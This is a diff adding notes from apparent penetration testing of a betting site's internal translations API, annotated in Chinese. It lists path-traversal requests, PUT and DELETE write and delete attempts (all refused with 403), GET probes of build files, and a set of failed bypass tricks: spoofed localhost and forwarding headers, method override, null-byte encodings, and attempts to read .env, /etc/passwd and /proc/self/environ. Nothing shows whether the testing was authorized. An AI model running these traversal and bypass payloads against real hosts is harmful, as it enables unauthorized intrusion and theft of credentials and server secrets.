@@ -1,0 +1,21 @@
+# PUT 写文件（生产 → 403）
+PUT /api/internal/translations/?lang=en-us&file=../../../../tmp/p3229.json HTTP/1.1
+Host: esportsbet.io
+Content-Type: application/json
+
+{"p3229":"probe"}
+# → HTTP/2 403 {"error":"Only available in development"}
+
+# DELETE（单语言 / 全语言）
+DELETE /api/internal/translations/?lang=en-us&file=../../../../tmp/p3229.json&key=zzz
+DELETE /api/internal/translations/?file=../../../../tmp/p3229.json&key=zzz&allLangs=true
+# → 均 403 Only available in development
+
+# GET 后缀过滤对照
+GET /api/internal/translations/?lang=en-us&file=../../../../.next/build-manifest.json  → 200
+GET /api/internal/translations/?lang=en-us&file=../../../../.next/BUILD_ID             → 404
+GET /api/internal/translations/?lang=en-us&file=../../../../.next/server/pages/api/internal/translations.js → 404（pages-manifest 证明该文件存在）
+
+# 无效绕过
+?dev=true / Host: localhost / X-Forwarded-For:127.0.0.1 / X-Real-IP / X-Forwarded-Host / Cookie NODE_ENV=development / lang=development / POST+X-HTTP-Method-Override:PUT / 去尾斜杠
+file=...%00.json / %2500 / .env.json / .env/../.env / /etc/passwd / /proc/self/environ
